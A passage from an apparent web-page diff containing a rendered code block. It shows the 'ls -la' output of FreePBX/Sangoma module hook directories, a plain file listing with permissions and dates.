+</span></span><span class=line><span class=ln>129</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>221</span> Nov  <span class=m>2</span>  <span class=m>2023</span> logrotate
+</span></span><span class=line><span class=ln>130</span><span class=cl>
+</span></span><span class=line><span class=ln>131</span><span class=cl>/var/www/html/admin/modules/pms/hooks/:
+</span></span><span class=line><span class=ln>132</span><span class=cl>total <span class=m>8</span>
+</span></span><span class=line><span class=ln>133</span><span class=cl>drwxr-xr-x.  <span class=m>2</span> asterisk asterisk   <span class=m>27</span> Nov <span class=m>30</span>  <span class=m>2025</span> .
+</span></span><span class=line><span class=ln>134</span><span class=cl>drwxrwxr-x. <span class=m>13</span> asterisk asterisk <span class=m>4096</span> Nov <span class=m>30</span>  <span class=m>2025</span> ..
+</span></span><span class=line><span class=ln>135</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>484</span> Nov  <span class=m>2</span>  <span class=m>2023</span> pms_logrotate
+</span></span><span class=line><span class=ln>136</span><span class=cl>
+</span></span><span class=line><span class=ln>137</span><span class=cl>/var/www/html/admin/modules/queuestats/hooks/:
+</span></span><span class=line><span class=ln>138</span><span class=cl>total <span class=m>8</span>
+</span></span><span class=line><span class=ln>139</span><span class=cl>drwxr-xr-x.  <span class=m>2</span> asterisk asterisk   <span class=m>23</span> Nov <span class=m>30</span>  <span class=m>2025</span> .
+</span></span><span class=line><span class=ln>140</span><span class=cl>drwxrwxr-x. <span class=m>10</span> asterisk asterisk <span class=m>4096</span> Nov <span class=m>30</span>  <span class=m>2025</span> ..
+</span></span><span class=line><span class=ln>141</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>449</span> Nov  <span class=m>2</span>  <span class=m>2023</span> logrotate
+</span></span><span class=line><span class=ln>142</span><span class=cl>
+</span></span><span class=line><span class=ln>143</span><span class=cl>/var/www/html/admin/modules/restapps/hooks/:
+</span></span><span class=line><span class=ln>144</span><span class=cl>total <span class=m>40</span>
+</span></span><span class=line><span class=ln>145</span><span class=cl>drwxr-xr-x.  <span class=m>2</span> asterisk asterisk    <span class=m>46</span> Nov <span class=m>30</span>  <span class=m>2025</span> .
+</span></span><span class=line><span class=ln>146</span><span class=cl>drwxrwxr-x. <span class=m>12</span> asterisk asterisk  <span class=m>4096</span> Nov <span class=m>30</span>  <span class=m>2025</span> ..
+</span></span><span class=line><span class=ln>147</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk   <span class=m>637</span> Nov  <span class=m>2</span>  <span class=m>2023</span> logrotate
+</span></span><span class=line><span class=ln>148</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>28839</span> Nov  <span class=m>2</span>  <span class=m>2023</span> update-contacts
+</span></span><span class=line><span class=ln>149</span><span class=cl>
+</span></span><span class=line><span class=ln>150</span><span class=cl>/var/www/html/admin/modules/sangomaconnect/hooks/:
+</span></span><span class=line><span class=ln>151</span><span class=cl>total <span class=m>56</span>
+</span></span><span class=line><span class=ln>152</span><span class=cl>drwxr-xr-x.  <span class=m>2</span> asterisk asterisk   <span class=m>163</span> Nov <span class=m>30</span>  <span class=m>2025</span> .
+</span></span><span class=line><span class=ln>153</span><span class=cl>drwxrwxr-x. <span class=m>14</span> asterisk asterisk  <span class=m>4096</span> Nov <span class=m>30</span>  <span class=m>2025</span> ..
+</span></span><span class=line><span class=ln>154</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>1363</span> Nov  <span class=m>2</span>  <span class=m>2023</span> client-ctl
+</span></span><span class=line><span class=ln>155</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>10801</span> Nov  <span class=m>2</span>  <span class=m>2023</span> fail2ban-generate
+</span></span><span class=line><span class=ln>156</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>4965</span> Nov  <span class=m>2</span>  <span class=m>2023</span> fail2ban-stop
+</span></span><span class=line><span class=ln>157</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>9454</span> Nov  <span class=m>2</span>  <span class=m>2023</span> install-proxy-client
+</span></span><span class=line><span class=ln>158</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk   <span class=m>783</span> Nov  <span class=m>2</span>  <span class=m>2023</span> logrotate
+</span></span><span class=line><span class=ln>159</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk   <span class=m>144</span> Nov  <span class=m>2</span>  <span class=m>2023</span> remove
+</span></span><span class=line><span class=ln>160</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk   <span class=m>685</span> Nov  <span class=m>2</span>  <span class=m>2023</span> uninstall
+</span></span><span class=line><span class=ln>161</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>2812</span> Nov  <span class=m>2</span>  <span class=m>2023</span> utils.php
+</span></span><span class=line><span class=ln>162</span><span class=cl>
+</span></span><span class=line><span class=ln>163</span><span class=cl>/var/www/html/admin/modules/sangomacrm/hooks/:
+</span></span><span class=line><span class=ln>164</span><span class=cl>total <span class=m>12</span>
+</span></span><span class=line><span class=ln>165</span><span class=cl>drwxr-xr-x.  <span class=m>2</span> asterisk asterisk   <span class=m>46</span> Nov <span class=m>30</span>  <span class=m>2025</span> .
+</span></span><span class=line><span class=ln>166</span><span class=cl>drwxrwxr-x. <span class=m>14</span> asterisk asterisk <span class=m>4096</span> Nov <span class=m>30</span>  <span class=m>2025</span> ..
+</span></span><span class=line><span class=ln>167</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>224</span> Nov  <span class=m>2</span>  <span class=m>2023</span> logrotate
+</span></span><span class=line><span class=ln>168</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>127</span> Nov  <span class=m>2</span>  <span class=m>2023</span> yum-update-curl
+</span></span><span class=line><span class=ln>169</span><span class=cl>
+</span></span><span class=line><span class=ln>170</span><span class=cl>/var/www/html/admin/modules/sangomartapi/hooks/:
+</span></span><span class=line><span class=ln>171</span><span class=cl>total <span class=m>4</span>
+</span></span><span class=line><span class=ln>172</span><span class=cl>drwxr-xr-x. <span class=m>2</span> asterisk asterisk  <span class=m>23</span> Nov <span class=m>30</span>  <span class=m>2025</span> .
+</span></span><span class=line><span class=ln>173</span><span class=cl>drwxrwxr-x. <span class=m>5</span> asterisk asterisk <span class=m>192</span> Nov <span class=m>30</span>  <span class=m>2025</span> ..
+</span></span><span class=line><span class=ln>174</span><span class=cl>-rwxr-xr-x. <span class=m>1</span> asterisk asterisk <span class=m>334</span> Nov  <span class=m>2</span>  <span class=m>2023</span> logrotate
+</span></span><span class=line><span class=ln>175</span><span class=cl>
+</span></span><span class=line><span class=ln>176</span><span class=cl>/var/www/html/admin/modules/sms/hooks/:
+</span></span><span class=line><span class=ln>177</span><span class=cl>total <span class=m>8</span>
+</span></span><span class=line><span class=ln>178</span><span class=cl>drwxr-xr-x.  <span class=m>2</span> asterisk asterisk   <span class=m>23</span> Nov <span class=m>30</span>  <span class=m>2025</span> .
+</span></span><span class=line><span class=ln>179</span><span class=cl>drwxrwxr-x. <span class=m>11</span> asterisk asterisk <span class=m>4096</span> Nov <span class=m>30</span>  <span class=m>2025</span> ..
+</span></span><span class=line><span class=ln>180</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>210</span> Nov  <span class=m>2</span>  <span class=m>2023</span> logrotate
+</span></span><span class=line><span class=ln>181</span><span class=cl>
+</span></span><span class=line><span class=ln>182</span><span class=cl>/var/www/html/admin/modules/synologyabb/hooks/:
+</span></span><span class=line><span class=ln>183</span><span class=cl>total <span class=m>60</span>
+</span></span><span class=line><span class=ln>184</span><span class=cl>drwxr-xr-x. <span class=m>2</span> asterisk asterisk   <span class=m>183</span> Nov <span class=m>30</span>  <span class=m>2025</span> .
+</span></span><span class=line><span class=ln>185</span><span class=cl>drwxrwxr-x. <span class=m>9</span> asterisk asterisk  <span class=m>4096</span> Nov <span class=m>30</span>  <span class=m>2025</span> ..
+</span></span><span class=line><span class=ln>186</span><span class=cl>-rwxr-xr-x. <span class=m>1</span> asterisk asterisk  <span class=m>4426</span> Nov  <span class=m>2</span>  <span class=m>2023</span> get-cli-status
+</span></span><span class=line><span class=ln>187</span><span class=cl>-rwxr-xr-x. <span class=m>1</span> asterisk asterisk  <span class=m>2275</span> Nov  <span class=m>2</span>  <span class=m>2023</span> get-cli-version
+</span></span><span class=line><span class=ln>188</span><span class=cl>-rwxr-xr-x. <span class=m>1</span> asterisk asterisk  <span class=m>2642</span> Nov  <span class=m>2</span>  <span class=m>2023</span> hook.parse.args.php
+</span></span><span class=line><span class=ln>189</span><span class=cl>-rwxr-xr-x. <span class=m>1</span> asterisk asterisk <span class=m>17770</span> Nov  <span class=m>2</span>  <span class=m>2023</span> run-install-agent
+</span></span><span class=line><span class=ln>190</span><span class=cl>-rwxr-xr-x. <span class=m>1</span> asterisk asterisk  <span class=m>5133</span> Nov  <span class=m>2</span>  <span class=m>2023</span> set-cli-create-connection
+</span></span><span class=line><span class=ln>191</span><span class=cl>-rwxr-xr-x. <span class=m>1</span> asterisk asterisk  <span class=m>4598</span> Nov  <span class=m>2</span>  <span class=m>2023</span> set-cli-logout
+</span></span><span class=line><span class=ln>192</span><span class=cl>-rwxr-xr-x. <span class=m>1</span> asterisk asterisk  <span class=m>2688</span> Nov  <span class=m>2</span>  <span class=m>2023</span> set-cli-reconnect
+</span></span><span class=line><span class=ln>193</span><span class=cl>
+</span></span><span class=line><span class=ln>194</span><span class=cl>/var/www/html/admin/modules/sysadmin/hooks/:
+</span></span><span class=line><span class=ln>195</span><span class=cl>total <span class=m>548</span>
+</span></span><span class=line><span class=ln>196</span><span class=cl>drwxr-xr-x.  <span class=m>2</span> asterisk asterisk  <span class=m>4096</span> Nov <span class=m>30</span>  <span class=m>2025</span> .
+</span></span><span class=line><span class=ln>197</span><span class=cl>drwxrwxr-x. <span class=m>16</span> asterisk asterisk  <span class=m>4096</span> Nov <span class=m>30</span>  <span class=m>2025</span> ..
+</span></span><span class=line><span class=ln>198</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>8521</span> Nov  <span class=m>2</span>  <span class=m>2023</span> activate-licence
+</span></span><span class=line><span class=ln>199</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>11576</span> Nov  <span class=m>2</span>  <span class=m>2023</span> check_certif_validity
+</span></span><span class=line><span class=ln>200</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>18308</span> Nov  <span class=m>2</span>  <span class=m>2023</span> config-pnpd
+</span></span><span class=line><span class=ln>201</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>22936</span> Nov  <span class=m>2</span>  <span class=m>2023</span> config-postfix
+</span></span><span class=line><span class=ln>202</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk   <span class=m>102</span> Nov  <span class=m>2</span>  <span class=m>2023</span> dump-iptables
+</span></span><span class=line><span class=ln>203</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>2604</span> Nov  <span class=m>2</span>  <span class=m>2023</span> fail2ban-apache-config
+</span></span><span class=line><span class=ln>204</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>25363</span> Nov  <span class=m>2</span>  <span class=m>2023</span> fail2ban-generate
+</span></span><span class=line><span class=ln>205</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>5469</span> Nov  <span class=m>2</span>  <span class=m>2023</span> fail2ban-getbanned
+</span></span><span class=line><span class=ln>206</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>3751</span> Nov  <span class=m>2</span>  <span class=m>2023</span> fail2ban-openvpn
+</span></span><span class=line><span class=ln>207</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>1293</span> Nov  <span class=m>2</span>  <span class=m>2023</span> fail2ban-start
+</span></span><span class=line><span class=ln>208</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk    <span class=m>83</span> Nov  <span class=m>2</span>  <span class=m>2023</span> fail2ban-stop
+</span></span><span class=line><span class=ln>209</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>1444</span> Nov  <span class=m>2</span>  <span class=m>2023</span> generate-pem
+</span></span><span class=line><span class=ln>210</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>4700</span> Nov  <span class=m>2</span>  <span class=m>2023</span> get_sslprotocol
+</span></span><span class=line><span class=ln>211</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>4299</span> Nov  <span class=m>2</span>  <span class=m>2023</span> import-sslconf
+</span></span><span class=line><span class=ln>212</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk   <span class=m>673</span> Nov  <span class=m>2</span>  <span class=m>2023</span> install-xactview-rpm
+</span></span><span class=line><span class=ln>213</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk   <span class=m>240</span> Nov  <span class=m>2</span>  <span class=m>2023</span> packetcapture-capture
+</span></span><span class=line><span class=ln>214</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk    <span class=m>28</span> Nov  <span class=m>2</span>  <span class=m>2023</span> poweroff
+</span></span><span class=line><span class=ln>215</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk    <span class=m>27</span> Nov  <span class=m>2</span>  <span class=m>2023</span> reboot
+</span></span><span class=line><span class=ln>216</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk   <span class=m>387</span> Nov  <span class=m>2</span>  <span class=m>2023</span> restart-apache
+</span></span><span class=line><span class=ln>217</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk   <span class=m>101</span> Nov  <span class=m>2</span>  <span class=m>2023</span> support-vpn-restart
+</span></span><span class=line><span class=ln>218</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>12757</span> Nov  <span class=m>2</span>  <span class=m>2023</span> support-vpn-start
+</span></span><span class=line><span class=ln>219</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk   <span class=m>241</span> Nov  <span class=m>2</span>  <span class=m>2023</span> support-vpn-stop
+</span></span><span class=line><span class=ln>220</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk   <span class=m>184</span> Nov  <span class=m>2</span>  <span class=m>2023</span> sysadmin-update
+</span></span><span class=line><span class=ln>221</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk   <span class=m>363</span> Nov  <span class=m>2</span>  <span class=m>2023</span> toggle-sshkeys-rpm
+</span></span><span class=line><span class=ln>222</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>2316</span> Nov  <span class=m>2</span>  <span class=m>2023</span> uninstall-scripts
+</span></span><span class=line><span class=ln>223</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>12897</span> Nov  <span class=m>2</span>  <span class=m>2023</span> update-dns
+</span></span><span class=line><span class=ln>224</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk   <span class=m>721</span> Nov  <span class=m>2</span>  <span class=m>2023</span> update-dnsmasq
+</span></span><span class=line><span class=ln>225</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>21278</span> Nov  <span class=m>2</span>  <span class=m>2023</span> update-ftp
+</span></span><span class=line><span class=ln>226</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>12700</span> Nov  <span class=m>2</span>  <span class=m>2023</span> update-hostname
+</span></span><span class=line><span class=ln>227</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>20480</span> Nov  <span class=m>2</span>  <span class=m>2023</span> update-interface
+</span></span><span class=line><span class=ln>228</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>5765</span> Nov  <span class=m>2</span>  <span class=m>2023</span> update-licence
+</span></span><span class=line><span class=ln>229</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>11686</span> Nov  <span class=m>2</span>  <span class=m>2023</span> update-mdadm
+</span></span><span class=line><span class=ln>230</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>38344</span> Nov  <span class=m>2</span>  <span class=m>2023</span> update-ports
+</span></span><span class=line><span class=ln>231</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>44963</span> Nov  <span class=m>2</span>  <span class=m>2023</span> update-sslconf
+</span></span><span class=line><span class=ln>232</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>12059</span> Nov  <span class=m>2</span>  <span class=m>2023</span> update-timezone
+</span></span><span class=line><span class=ln>233</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>9048</span> Nov  <span class=m>2</span>  <span class=m>2023</span> update-timezone-no-restart
+</span></span><span class=line><span class=ln>234</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>19280</span> Nov  <span class=m>2</span>  <span class=m>2023</span> update-ups
+</span></span><span class=line><span class=ln>235</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>36127</span> Nov  <span class=m>2</span>  <span class=m>2023</span> update-vpnserver
+</span></span><span class=line><span class=ln>236</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>20200</span> Nov  <span class=m>2</span>  <span class=m>2023</span> update-vpnserver-add
+</span></span><span class=line><span class=ln>237</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>12780</span> Nov  <span class=m>2</span>  <span class=m>2023</span> update-vpnserver-delete
+</span></span><span class=line><span class=ln>238</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>19353</span> Nov  <span class=m>2</span>  <span class=m>2023</span> wifi-associate
+</span></span><span class=line><span class=ln>239</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>17096</span> Nov  <span class=m>2</span>  <span class=m>2023</span> wifi-scan
+</span></span><span class=line><span class=ln>240</span><span class=cl>
+</span></span><span class=line><span class=ln>241</span><span class=cl>/var/www/html/admin/modules/ucp/hooks/:
+</span></span><span class=line><span class=ln>242</span><span class=cl>total <span class=m>8</span>
+</span></span><span class=line><span class=ln>243</span><span class=cl>drwxr-xr-x.  <span class=m>2</span> asterisk asterisk   <span class=m>23</span> Nov <span class=m>30</span>  <span class=m>2025</span> .
+</span></span><span class=line><span class=ln>244</span><span class=cl>drwxrwxr-x. <span class=m>10</span> asterisk asterisk <span class=m>4096</span> Nov <span class=m>30</span>  <span class=m>2025</span> ..
+</span></span><span class=line><span class=ln>245</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>473</span> Nov  <span class=m>2</span>  <span class=m>2023</span> logrotate
+</span></span><span class=line><span class=ln>246</span><span class=cl>
+</span></span><span class=line><span class=ln>247</span><span class=cl>/var/www/html/admin/modules/vega/hooks/:
+</span></span><span class=line><span class=ln>248</span><span class=cl>total <span class=m>20</span>
+</span></span><span class=line><span class=ln>249</span><span class=cl>drwxr-xr-x. <span class=m>2</span> asterisk asterisk    <span class=m>30</span> Nov <span class=m>30</span>  <span class=m>2025</span> .
+</span></span><span class=line><span class=ln>250</span><span class=cl>drwxrwxr-x. <span class=m>9</span> asterisk asterisk  <span class=m>4096</span> Nov <span class=m>30</span>  <span class=m>2025</span> ..
+</span></span><span class=line><span class=ln>251</span><span class=cl>-rwxr-xr-x. <span class=m>1</span> asterisk asterisk <span class=m>14859</span> Nov  <span class=m>2</span>  <span class=m>2023</span> vega-bridge-hook
+</span></span><span class=line><span class=ln>252</span><span class=cl>
+</span></span><span class=line><span class=ln>253</span><span class=cl>/var/www/html/admin/modules/vqplus/hooks/:
+</span></span><span class=line><span class=ln>254</span><span class=cl>total <span class=m>8</span>
+</span></span><span class=line><span class=ln>255</span><span class=cl>drwxr-xr-x.  <span class=m>2</span> asterisk asterisk   <span class=m>23</span> Nov <span class=m>30</span>  <span class=m>2025</span> .
+</span></span><span class=line><span class=ln>256</span><span class=cl>drwxrwxr-x. <span class=m>14</span> asterisk asterisk <span class=m>4096</span> Nov <span class=m>30</span>  <span class=m>2025</span> ..
+</span></span><span class=line><span class=ln>257</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>289</span> Nov  <span class=m>2</span>  <span class=m>2023</span> logrotate
+</span></span><span class=line><span class=ln>258</span><span class=cl>
+</span></span><span class=line><span class=ln>259</span><span class=cl>/var/www/html/admin/modules/xmpp/hooks/:
+</span></span><span class=line><span class=ln>260</span><span class=cl>total <span class=m>24</span>
+</span></span><span class=line><span class=ln>261</span><span class=cl>drwxr-xr-x.  <span class=m>2</span> asterisk asterisk  <span class=m>110</span> Nov <span class=m>30</span>  <span class=m>2025</span> .
+</span></span><span class=line><span class=ln>262</span><span class=cl>drwxrwxr-x. <span class=m>11</span> asterisk asterisk <span class=m>4096</span> Nov <span class=m>30</span>  <span class=m>2025</span> ..
+</span></span><span class=line><span class=ln>263</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>278</span> Nov  <span class=m>2</span>  <span class=m>2023</span> logrotate
+</span></span><span class=line><span class=ln>264</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>2128</span> Nov  <span class=m>2</span>  <span class=m>2023</span> mongodb-install
+</span></span><span class=line><span class=ln>265</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk   <span class=m>21</span> Nov  <span class=m>2</span>  <span class=m>2023</span> mongodb-start
+</span></span><span class=line><span class=ln>266</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>2072</span> Nov  <span class=m>2</span>  <span class=m>2023</span> node-install
+</span></span><span class=line><span class=ln>267</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>1854</span> Nov  <span class=m>2</span>  <span class=m>2023</span> prosody-removal
+</span></span><span class=line><span class=ln>268</span><span class=cl>
+</span></span><span class=line><span class=ln>269</span><span class=cl>/var/www/html/admin/modules/zulu/hooks/:
+</span></span><span class=line><span class=ln>270</span><span class=cl>total <span class=m>20</span>
+</span></span><span class=line><span class=ln>271</span><span class=cl>drwxr-xr-x.  <span class=m>2</span> asterisk asterisk   <span class=m>48</span> Nov <span class=m>30</span>  <span class=m>2025</span> .
+</span></span><span class=line><span class=ln>272</span><span class=cl>drwxrwxr-x. <span class=m>12</span> asterisk asterisk <span class=m>4096</span> Nov <span class=m>30</span>  <span class=m>2025</span> ..
+</span></span><span class=line><span class=ln>273</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>8449</span> Nov  <span class=m>2</span>  <span class=m>2023</span> fail2ban-generate
+</span></span><span class=line><span class=ln>274</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>280</span> Nov  <span class=m>2</span>  <span class=m>2023</span> logrotate
+</span></span><span class=line><span class=ln>275</span><span class=cl><span class=o>[</span>asterisk@connected incron.d<span class=o>]</span>$
+</span></span></code></pre></div></div></details></div><div class="codeblock__body code-output__full" hidden><pre><code>[asterisk@connected incron.d]$ ls -la /var/www/html/admin/modules/*/hooks/
+/var/www/html/admin/modules/adv_recovery/hooks/:
+total 20
+drwxr-xr-x.  2 asterisk asterisk   46 Nov 30  2025 .
+drwxrwxr-x. 12 asterisk asterisk 4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk  295 Nov  2  2023 logrotate
+-rwxr-xr-x.  1 asterisk asterisk 9315 Nov  2  2023 post-switchover
+
+/var/www/html/admin/modules/api/hooks/:
+total 12
+drwxr-xr-x.  2 asterisk asterisk   49 Nov 30  2025 .
+drwxrwxr-x. 15 asterisk asterisk 4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk 1249 Nov  2  2023 fwconsole-commands
+-rwxr-xr-x.  1 asterisk asterisk  216 Nov  2  2023 logrotate
+
+/var/www/html/admin/modules/backup/hooks/:
+total 20
+drwxr-xr-x.  2 asterisk asterisk   94 Nov 30  2025 .
+drwxrwxr-x. 17 asterisk asterisk 4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk  150 Nov  2  2023 clearunuseddevices
+-rwxr-xr-x.  1 asterisk asterisk  215 Nov  2  2023 logrotate
+-rwxr-xr-x.  1 asterisk asterisk 2364 Nov  2  2023 perform-backup
+-rwxr-xr-x.  1 asterisk asterisk 1109 Nov  2  2023 perform-restore
+
+/var/www/html/admin/modules/cdrpro/hooks/:
+total 8
+drwxrwxr-x.  2 asterisk asterisk   23 Nov 30  2025 .
+drwxrwxr-x. 13 asterisk asterisk 4096 Nov 30  2025 ..
+-rw-rw-r--.  1 asterisk asterisk  280 Nov  2  2023 logrotate
+
+/var/www/html/admin/modules/certman/hooks/:
+total 8
+drwxr-xr-x.  2 asterisk asterisk   28 Nov 30  2025 .
+drwxrwxr-x. 12 asterisk asterisk 4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk  210 Nov  2  2023 fix-le-root-ca
+
+/var/www/html/admin/modules/cloudmigration/hooks/:
+total 12
+drwxr-xr-x. 2 asterisk asterisk   47 Nov 30  2025 .
+drwxrwxr-x. 9 asterisk asterisk  278 Nov 30  2025 ..
+-rwxr-xr-x. 1 asterisk asterisk 5964 Nov  2  2023 download-s3-file
+-rwxr-xr-x. 1 asterisk asterisk  212 Nov  2  2023 logrotate
+
+/var/www/html/admin/modules/core/hooks/:
+total 8
+drwxr-xr-x.  2 asterisk asterisk   23 Nov 30  2025 .
+drwxrwxr-x. 20 asterisk asterisk 4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk  670 Nov  2  2023 logrotate
+
+/var/www/html/admin/modules/dahdiconfig/hooks/:
+total 8
+drwxr-xr-x. 2 asterisk asterisk   26 Nov 30  2025 .
+drwxrwxr-x. 9 asterisk asterisk 4096 Nov 30  2025 ..
+-rwxr-xr-x. 1 asterisk asterisk  438 Nov  2  2023 restartdahdi
+
+/var/www/html/admin/modules/endpoint/hooks/:
+total 28
+drwxr-xr-x.  2 asterisk asterisk    68 Nov 30  2025 .
+drwxrwxr-x. 13 asterisk asterisk  4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk  6709 Nov  2  2023 delete-token
+-rwxr-xr-x.  1 asterisk asterisk 11714 Nov  2  2023 dpma-install-hook
+-rwxr-xr-x.  1 asterisk asterisk   207 Nov  2  2023 logrotate
+
+/var/www/html/admin/modules/filestore/hooks/:
+total 8
+drwxr-xr-x.  2 asterisk asterisk   23 Nov 30  2025 .
+drwxrwxr-x. 11 asterisk asterisk 4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk  549 Nov  2  2023 addpubkey
+
+/var/www/html/admin/modules/firewall/hooks/:
+total 120
+drwxr-xr-x.  2 asterisk asterisk  4096 Nov 30  2025 .
+drwxrwxr-x. 13 asterisk asterisk  4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk  3674 Nov  2  2023 addnetwork
+-rwxr-xr-x.  1 asterisk asterisk  2763 Nov  2  2023 addrfcnetworks
+-rwxr-xr-x.  1 asterisk asterisk  2765 Nov  2  2023 changenetwork
+-rwxr-xr-x.  1 asterisk asterisk    40 Nov  2  2023 disable-fail2ban
+-rwxr-xr-x.  1 asterisk asterisk  3121 Nov  2  2023 dynamic-jails
+-rwxr-xr-x.  1 asterisk asterisk    39 Nov  2  2023 enable-fail2ban
+-rwxr-xr-x.  1 asterisk asterisk  1414 Nov  2  2023 firewall
+-rwxr-xr-x.  1 asterisk asterisk   143 Nov  2  2023 fixcustomrules
+-rwxr-xr-x.  1 asterisk asterisk  1785 Nov  2  2023 get-dynamic-ignoreip
+-rwxr-xr-x.  1 asterisk asterisk   531 Nov  2  2023 get-sipfail2ban
+-rwxr-xr-x.  1 asterisk asterisk  1557 Nov  2  2023 getiptables
+-rwxr-xr-x.  1 asterisk asterisk   957 Nov  2  2023 jails-integrity
+-rwxr-xr-x.  1 asterisk asterisk  1504 Nov  2  2023 removeallblocks
+-rwxr-xr-x.  1 asterisk asterisk  2804 Nov  2  2023 removenetwork
+-rwxr-xr-x.  1 asterisk asterisk    53 Nov  2  2023 reset-fail2ban
+-rwxr-xr-x.  1 asterisk asterisk  2381 Nov  2  2023 stopfirewall
+-rwxr-xr-x.  1 asterisk asterisk   299 Nov  2  2023 uninstall
+-rwxr-xr-x.  1 asterisk asterisk  3086 Nov  2  2023 updateinterfaces
+-rwxr-xr-x.  1 asterisk asterisk  2684 Nov  2  2023 updateipset
+-rwxr-xr-x.  1 asterisk asterisk  1889 Nov  2  2023 validator.php
+-rwxr-xr-x.  1 asterisk asterisk 29335 Nov  2  2023 voipfirewalld
+
+/var/www/html/admin/modules/framework/hooks/:
+total 28
